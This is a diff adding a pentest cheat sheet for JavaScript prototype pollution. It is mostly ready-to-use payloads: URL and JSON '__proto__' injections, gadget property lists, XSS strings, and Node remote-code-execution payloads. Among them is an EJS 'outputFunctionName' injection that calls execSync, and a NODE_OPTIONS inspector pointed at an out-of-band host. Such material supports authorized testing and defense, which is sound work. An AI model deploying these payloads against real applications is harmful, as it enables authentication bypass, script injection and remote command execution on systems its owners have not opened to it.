@@ -1,0 +1,69 @@
+# Prototype Pollution (client-side & server-side) + gadget chains
+# Pollute Object.prototype so an attacker-controlled property appears on every
+# object, then trigger a "gadget" that reads it into a dangerous sink.
+# Authorized targets only.
+
+# ── 1. Client-side detection (browser console) ────────────────────────────────
+# After interacting with the app, check:
+Object.prototype.polluted           // undefined normally
+# URL-based pollution sinks (hash/query parsed into objects):
+?__proto__[polluted]=1
+?__proto__.polluted=1
+?constructor[prototype][polluted]=1
+#__proto__[polluted]=1
+#constructor.prototype.polluted=1
+# then re-check  Object.prototype.polluted === "1"
+
+# ── 2. JSON body pollution (server-side) ──────────────────────────────────────
+{"__proto__":{"polluted":true}}
+{"__proto__":{"isAdmin":true}}
+{"constructor":{"prototype":{"polluted":true}}}
+{"a":{"__proto__":{"polluted":true}}}
+# deep-merge targets: lodash merge/defaultsDeep/set, jQuery $.extend(true,...),
+#   Hoek/Objection/mongoose, any recursive Object.assign on attacker JSON.
+
+# ── 3. Common exploitable gadget properties ───────────────────────────────────
+# Pollute these to hijack behavior downstream:
+__proto__.polluted
+__proto__.isAdmin / role / admin                         # authz gadget
+__proto__.cookie / headers                               # HTTP client gadget
+__proto__.src / html / template                           # template/XSS gadget
+__proto__.shell / NODE_OPTIONS / env / argv0 / execArgv   # RCE gadget (child_process)
+__proto__.exports.something
+__proto__.outputFunctionName                              # EJS RCE gadget
+__proto__.pretty / __proto__.main / __proto__.self        # Pug / handlebars gadgets
+
+# ── 4. Client-side PP → XSS (library gadgets) ─────────────────────────────────
+# Pollute a property a sanitizer/template reads, then it injects HTML:
+?__proto__[innerHTML]=<img/src/onerror=alert(1)>
+?__proto__[src]=data:,alert(1)
+# Sanitizer bypass gadgets exist for sanitize-html, DOMPurify configs, Vue, etc.
+# PortSwigger "DOM Invader" auto-finds PP sources/sinks/gadgets.
+
+# ── 5. Server-side PP → RCE (Node) via child_process gadgets ──────────────────
+# If the app later spawns a process, pollute the options object it uses:
+{"__proto__":{"shell":"node","NODE_OPTIONS":"--inspect=OOB:9229"}}
+{"__proto__":{"argv0":"node","shell":"/proc/self/exe","env":{"EVIL":"1"}}}
+# EJS RCE classic (CVE-class): pollute outputFunctionName:
+{"__proto__":{"outputFunctionName":"x;process.mainModule.require('child_process').execSync('id');//"}}
+
+# ── 6. Server-side PP → other impacts ─────────────────────────────────────────
+# - Reflected content-type/status gadgets → XSS/open-redirect
+# - Pollute a config default that disables auth / changes a DB query
+# - DoS: pollute a prototype used in hot paths
+
+# ── 7. URL-parameter formats to try (frameworks parse these to nested objects) ─
+a[__proto__][x]=1
+a[constructor][prototype][x]=1
+__proto__.x=1
+__proto__[x]=1
+# body (urlencoded):  __proto__[x]=1   or   constructor[prototype][x]=1
+
+# ── TOOLS ───────────────────────────────────────────────────────────────────
+# Client: DOM Invader (Burp), ppmap, proto-find (console script), pp-finder
+# Server: server-side-prototype-pollution-gadgets (Kettle), nuclei pp templates
+# Research: PortSwigger "Server-side prototype pollution" (Kettle, 2023)
+
+# ── CONFIRM ───────────────────────────────────────────────────────────────────
+# Prove a real sink: XSS firing, auth bypass with a polluted flag, or OOB/RCE.
+# Object.prototype.polluted=true alone is a lead, not impact.
